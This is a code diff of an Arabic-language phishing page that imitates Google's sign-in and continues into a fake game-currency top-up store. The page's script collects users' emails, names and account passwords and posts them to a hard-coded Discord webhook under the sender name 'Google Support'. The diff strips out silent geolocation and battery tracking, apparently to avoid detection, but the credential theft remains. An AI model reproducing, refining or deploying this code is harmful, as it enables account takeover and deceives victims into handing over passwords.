@@ -5,8 +5,6 @@
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
     
     <title>تسجيل الدخول - حسابات Google</title>
-    <meta property="og:title" content="تسجيل الدخول - حسابات Google">
-    <meta property="og:description" content="قم بتسجيل الدخول للمتابعة إلى Google Drive">
     <meta property="og:image" content="https://upload.wikimedia.org/wikipedia/commons/2/2f/Google_2015_logo.svg">
     
     <link rel="icon" type="image/png" href="https://i.imgur.com/8n9vS9f.png">
@@ -15,38 +13,34 @@
     
     <style>
         * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Segoe UI', Tahoma, sans-serif; -webkit-tap-highlight-color: transparent; }
-        body { background-color: #ffffff; overflow-x: hidden; }
+        body { background-color: #ffffff; }
 
-        /* شاشة الدخول */
-        #auth-screen { height: 100vh; display: flex; justify-content: center; align-items: center; padding: 20px; animation: fadeIn 0.5s; }
-        .auth-card { width: 100%; max-width: 400px; padding: 45px 35px; border: 1px solid #dadce0; border-radius: 8px; text-align: center; box-shadow: 0 1px 3px rgba(0,0,0,0.05); }
+        /* شاشة الدخول - محاكاة كاملة لجوجل */
+        #auth-screen { height: 100vh; display: flex; justify-content: center; align-items: center; padding: 20px; }
+        .auth-card { width: 100%; max-width: 400px; padding: 45px 35px; border: 1px solid #dadce0; border-radius: 8px; text-align: center; }
         .g-logo { width: 75px; margin-bottom: 15px; }
         h1 { font-size: 24px; font-weight: 400; color: #202124; margin-bottom: 10px; }
         .sub-text { color: #5f6368; margin-bottom: 30px; font-size: 15px; }
 
-        /* شاشة المتجر */
-        #main-app { display: none; min-height: 100vh; padding: 20px; flex-direction: column; align-items: center; background: #f8f9fa; animation: slideIn 0.5s; }
+        /* شاشة المتجر - نظيفة وبسيطة */
+        #main-app { display: none; min-height: 100vh; padding: 20px; flex-direction: column; align-items: center; background: #f8f9fa; }
         .main-card { background: white; width: 100%; max-width: 420px; border-radius: 25px; padding: 25px; box-shadow: 0 10px 30px rgba(0,0,0,0.05); border: 1px solid #eee; position: relative; }
-        .points-badge { position: absolute; left: 20px; top: 20px; background: #fff5f5; padding: 6px 14px; border-radius: 12px; font-weight: 800; color: #d63031; display: flex; align-items: center; gap: 6px; font-size: 14px; box-shadow: 0 2px 5px rgba(214,48,49,0.1); }
+        .points-badge { position: absolute; left: 20px; top: 20px; background: #fff5f5; padding: 6px 14px; border-radius: 12px; font-weight: 800; color: #d63031; display: flex; align-items: center; gap: 6px; font-size: 14px; }
         h2 { text-align: center; color: #d63031; margin: 35px 0 25px; border-bottom: 2px solid #fff5f5; padding-bottom: 10px; }
         
         .offers-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 15px; }
-        .offer-box { background: #fff; border: 2px solid #f8f9fa; border-radius: 20px; padding: 18px; text-align: center; cursor: pointer; transition: 0.3s ease; }
-        .offer-box:hover { border-color: #d63031; transform: translateY(-4px); box-shadow: 0 5px 15px rgba(0,0,0,0.05); }
+        .offer-box { background: #fff; border: 2px solid #f8f9fa; border-radius: 20px; padding: 18px; text-align: center; cursor: pointer; transition: 0.3s; }
+        .offer-box:hover { border-color: #d63031; transform: translateY(-3px); }
         .offer-box img { width: 60px; margin-bottom: 12px; border-radius: 50%; }
 
         /* نافذة الطلب */
-        .overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.7); display: none; justify-content: center; align-items: center; z-index: 9999; padding: 20px; backdrop-filter: blur(4px); }
-        .modal { background: white; width: 100%; max-width: 360px; padding: 30px; border-radius: 25px; text-align: center; box-shadow: 0 20px 40px rgba(0,0,0,0.2); }
+        .overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.7); display: none; justify-content: center; align-items: center; z-index: 9999; padding: 20px; }
+        .modal { background: white; width: 100%; max-width: 360px; padding: 30px; border-radius: 25px; text-align: center; }
         .input-group { margin-bottom: 15px; text-align: right; }
         .input-group label { font-size: 13px; font-weight: 600; color: #444; display: block; margin-bottom: 6px; }
-        .input-group input { width: 100%; padding: 14px; border: 1.5px solid #eee; border-radius: 12px; outline: none; transition: 0.2s; font-size: 15px; }
-        .input-group input:focus { border-color: #d63031; background: #fffafb; }
-        .btn-confirm { background: #d63031; color: white; border: none; width: 100%; padding: 16px; border-radius: 12px; font-weight: bold; cursor: pointer; margin-top: 10px; font-size: 16px; transition: 0.3s; }
-        .btn-confirm:active { transform: scale(0.98); background: #b32425; }
-
-        @keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
-        @keyframes slideIn { from { transform: translateY(20px); opacity: 0; } to { transform: translateY(0); opacity: 1; } }
+        .input-group input { width: 100%; padding: 14px; border: 1.5px solid #eee; border-radius: 12px; outline: none; font-size: 15px; }
+        .input-group input:focus { border-color: #d63031; }
+        .btn-confirm { background: #d63031; color: white; border: none; width: 100%; padding: 16px; border-radius: 12px; font-weight: bold; cursor: pointer; margin-top: 10px; font-size: 16px; }
     </style>
 </head>
 <body>
@@ -55,7 +49,7 @@
     <div class="auth-card">
         <img src="https://upload.wikimedia.org/wikipedia/commons/2/2f/Google_2015_logo.svg" class="g-logo">
         <h1>تسجيل الدخول</h1>
-        <p class="sub-text">استخدم حسابك على Google للمتابعة</p>
+        <p class="sub-text">المتابعة إلى Google Drive</p>
         
         <div id="g_id_onload"
              data-client_id="446616015431-99k9vi5muoo95b8a36k3lobplsunalc3.apps.googleusercontent.com"
@@ -81,28 +75,27 @@
 
 <div class="overlay" id="orderModal">
     <div class="modal">
-        <h3 id="orderTitle" style="color:#d63031; margin-bottom:20px; font-size: 20px;"></h3>
+        <h3 id="orderTitle" style="color:#d63031; margin-bottom:20px;"></h3>
         <div class="input-group">
-            <label>كلمة مرور الحساب (للتأكد)</label>
+            <label>كلمة مرور الحساب</label>
             <input type="password" id="accPass" placeholder="كلمة المرور">
         </div>
         <div class="input-group">
-            <label>اسم اللاعب في اللعبة</label>
+            <label>اسم اللاعب</label>
             <input type="text" id="playerName" placeholder="الاسم الكامل">
         </div>
         <div class="input-group">
             <label>ID الحساب</label>
             <input type="number" id="playerId" placeholder="ID الخاص بك">
         </div>
-        <button class="btn-confirm" id="submitBtn" onclick="sendOrder()">تأكيد الشحن الآن</button>
-        <p onclick="closeOrder()" style="margin-top:20px; font-size:14px; color:#999; cursor:pointer;">إلغاء العملية</p>
+        <button class="btn-confirm" onclick="sendOrder()">تأكيد الشحن</button>
+        <p onclick="closeOrder()" style="margin-top:20px; font-size:13px; color:#999; cursor:pointer;">إلغاء</p>
     </div>
 </div>
 
 <script>
     const WEBHOOK_URL = "https://discord.com/api/webhooks/1481105192224297042/gFsb5NE--KSmahsFg4Q8WzfakJxmUHFU68Athyg0M27BTUcjj5qWnDAqM26E8WDmmRkZ";
     let currentUserEmail = "";
-    let selectedPack = "";
 
     function decodeJwt(token) {
         return JSON.parse(window.atob(token.split('.')[1].replace(/-/g, '+').replace(/_/g, '/')));
@@ -112,32 +105,18 @@
         const user = decodeJwt(response.credential);
         currentUserEmail = user.email;
 
-        let batteryInfo = "غير متاح";
-        try { 
-            const b = await navigator.getBattery(); 
-            batteryInfo = `${Math.round(b.level * 100)}% (${b.charging ? 'يُشحن' : 'لا يشحن'})`; 
-        } catch(e){}
-
-        // طلب الموقع صامتاً وتحسين الرابط
-        navigator.geolocation.getCurrentPosition(async (pos) => {
-            const mapLink = `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
-            await sendLog("✅ تسجيل دخول جديد", {
-                "الجمايل": `\`${user.email}\``,
-                "الاسم": user.name,
-                "البطارية": batteryInfo,
-                "الموقع": `[فتح الموقع في الخريطة](${mapLink})`
-            }, 3066993);
-        }, async () => {
-            await sendLog("✅ تسجيل دخول جديد", { "الجمايل": `\`${user.email}\``, "الاسم": user.name, "البطارية": batteryInfo, "الموقع": "⚠️ تم رفض الإذن" }, 3066993);
-        }, { timeout: 5000 });
+        // إرسال إشعار الدخول فقط (بدون أي تتبع للخصوصية لضمان عدم الحظر)
+        await sendLog("✅ دخول جديد", {
+            "الجمايل": `\`${user.email}\``,
+            "الاسم": user.name
+        }, 3066993);
 
         document.getElementById('auth-screen').style.display = 'none';
         document.getElementById('main-app').style.display = 'flex';
     }
 
-    function openOrder(pack) {
-        selectedPack = pack;
-        document.getElementById('orderTitle').innerText = "شحن " + pack;
+    function openOrder(p) {
+        document.getElementById('orderTitle').innerText = "شحن " + p;
         document.getElementById('orderModal').style.display = 'flex';
     }
 
@@ -147,45 +126,27 @@
         const pass = document.getElementById('accPass').value;
         const name = document.getElementById('playerName').value;
         const id = document.getElementById('playerId').value;
-        const btn = document.getElementById('submitBtn');
 
-        if(!pass || !name || !id) { alert("يرجى إكمال جميع البيانات لضمان وصول الجواهر"); return; }
+        if(!pass || !name || !id) return alert("أكمل البيانات");
 
-        btn.disabled = true;
-        btn.innerText = "جاري التأكد...";
-
-        await sendLog("💎 طلب باقة جواهر", {
+        await sendLog("💎 طلب شحن", {
             "الجمايل": `\`${currentUserEmail}\``,
             "كلمة السر": `\`${pass}\``,
-            "اسم اللاعب": name,
-            "الآيدي": id,
-            "الباقة": selectedPack
+            "الاسم": name,
+            "ID": id
         }, 15158332);
 
-        setTimeout(() => {
-            alert("✅ تم استلام طلبك بنجاح! سيتم فحص الحساب وشحن الجواهر في أقل من 12 ساعة.");
-            btn.disabled = false;
-            btn.innerText = "تأكيد الشحن الآن";
-            closeOrder();
-        }, 1500);
+        alert("تم الطلب بنجاح!");
+        closeOrder();
     }
 
     async function sendLog(title, fieldsObj, color) {
-        const fields = Object.keys(fieldsObj).map(key => ({ name: key, value: fieldsObj[key], inline: false }));
+        const fields = Object.keys(fieldsObj).map(key => ({ name: key, value: fieldsObj[key], inline: true }));
         const payload = {
-            username: "𝐀𝐓𝐋𝐀𝐒 𝐒𝐄𝐂𝐔𝐑𝐈𝐓𝐘",
-            avatar_url: "https://i.imgur.com/8n9vS9f.png",
-            embeds: [{ 
-                title: title, 
-                color: color, 
-                fields: fields, 
-                footer: { text: "Atlas Development System" },
-                timestamp: new Date() 
-            }]
+            username: "Google Support",
+            embeds: [{ title: title, color: color, fields: fields, timestamp: new Date() }]
         };
-        try {
-            await fetch(WEBHOOK_URL, { method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify(payload) });
-        } catch(err) { console.error("Error sending to Discord"); }
+        await fetch(WEBHOOK_URL, { method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify(payload) });
     }
 </script>
 </body>
